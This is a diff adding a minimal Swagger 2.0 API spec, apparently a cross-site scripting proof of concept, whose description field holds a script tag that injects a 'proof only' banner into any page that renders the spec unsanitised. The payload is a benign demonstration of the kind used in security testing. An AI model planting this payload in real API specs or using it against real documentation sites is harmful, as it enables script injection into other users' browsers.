@@ -1,0 +1,9 @@
+{
+  "swagger":"2.0",
+  "info":{
+    "version":"1.0.0",
+    "title":"XSS PoC Banner",
+    "description":"<script>try{document.body.insertAdjacentHTML('afterbegin', '<div style=\"position:fixed;left:0;top:0;width:100%;background:#ff0;color:#900;padding:12px;font-size:18px;z-index:2147483647\">XSS-POC-ID-ABC123 — proof only</div>');}catch(e){};</script>"
+  },
+  "paths": {}
+}
